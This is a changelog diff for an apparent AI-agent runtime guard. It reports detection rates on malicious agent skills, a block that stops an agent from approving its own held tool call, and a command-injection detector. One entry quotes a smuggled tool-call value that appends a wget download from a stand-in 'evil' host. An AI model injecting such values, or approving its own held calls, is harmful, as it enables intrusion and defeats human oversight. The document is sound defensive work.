@@ -53,11 +53,18 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
   keeps every decision, allowed ones included. Before, a call held on the
   local guard could not be approved
   ([runtime guard](docs/runtime-guard.md#deciding-a-held-call-on-the-local-guard),
-  [ADR-0090](docs/adr/0090-approvals-on-the-local-guard.md)).
+  [ADR-0091](docs/adr/0091-approvals-on-the-local-guard.md)).
 - With that listener, a tool call that names its port is blocked in every flow
   mode, so that an agent does not approve its own held call through a tool.
   The approver key is still what protects the approval: on one operating system
   user that is weaker than a separate reviewer.
+
+### Added (wild skill test, set 1 scored, 2026-12-29)
+
+- [bench/reports/2026-12-29-wild-skills-set-1.md](bench/reports/2026-12-29-wild-skills-set-1.md): the skill check frozen at `b5c44b88` scored one time on Datadog's malicious skills. **11 of 69 unseen skills caught (15.9%)**, 5 of 62 of seen campaigns; all 39 skills of one install-this-first campaign are missed.
+- On the same unseen skills Cisco's skill-scanner catches 21 (22 with data flow), agent-audit 18 and SkillSpector 21 at its gate (38 on any high finding): Cigua is behind each.
+- The protocol changed before any scan: Datadog's label confirms a skill in place of a hand check, tests are left out by name, and addresses link campaigns by a fixed rule. The near-copy measure was fixed before the set was fetched.
+- `hack/eval/wildskills/`: `gather.py`, `campaigns/` and `runset.py` (unpack, layout, a run that refuses a machine with a network, findings without their text), with tests.
 
 ### Added (fix round 4 of the skill check is scored, 2026-12-29)
 
@@ -65,6 +72,16 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 - **The aim of 1 in 100 published skills is missed on two new sets:** 24 of 662 skills from 40 repositories fail the gate (3.6%, 20 false alarms; the rules before fail 25), and 33 of 1,438 skills of SkillHub (2.3%, 17 false alarms; a lower bound, as the set leaves out skills that need an account or a key). The fewer false alarms on the benchmark did not carry over. B667 stays open.
 - A first freeze of the same day was withdrawn after 660 of 7,321 skills had been scanned; its answers were not read ([PROTOCOL.md](hack/eval/malskillbench/PROTOCOL.md)).
 - `hack/eval/malskillbench/skills.py`: `score --no-indicators` measures the rules without the feed; `published` takes several `--seen` outputs and `--seen-table` for the contents of earlier sets; `skillhub` fetches the set of `PROTOCOL-skillhub.md`.
+
+### Changed (a command injection is recognised by its form; coraza-crs 0.11.0, 2026-12-29)
+
+- A value that ends a command line and adds a command is `CG-CODE-001` whatever program it names, also in a tool call, where `{"host": "127.0.0.1; wget http://evil/x"}` passed before: `plugins/coraza-detector/detector/shellform.go` reads separators, substitutions and line breaks in every quoting, under percent codes and string escapes, and names hidden by quotes, `${IFS}`, braces, wildcards or a slice of a variable ([ADR-0090](docs/adr/0090-command-injection-by-form.md)). It replaces the pattern of 0.10.0. Arguments declared as a command or a program, and the text of a file, are not read by it.
+- On 180 published command injection flaws that nothing here had seen, sent as tool calls, the guard blocks 127 of 179 (70.9%, 98 before); on the injection strings of FuzzDB's held-out half 36 of 45 (20 before). The whole FuzzDB half, most of it bare program names, goes from 105 to 116 of 499. On 738 ordinary values with shell characters the new reader reports 5 ([report](bench/reports/2026-12-29-external-suites.md#round-3-command-injection-by-its-form-coraza-crs-0110)).
+- **Behaviour change:** a whole command line in an argument with a neutral name (`value`, `step`) is now blocked. Name the argument `command`, or set `CG-CODE-001` to `flag` for that tool.
+
+### Added (command injection suites)
+
+- Suites `nuclei-cmdi-dev` and `-held` and `arg-values-dev` and `-held`, built by `hack/bench/pinned_files.py` from files pinned one by one; `hack/bench/cmdi_parts.py` cuts FuzzDB's list by the kind of row.
 
 ### Changed (roadmap: flow control has a release bar)
 
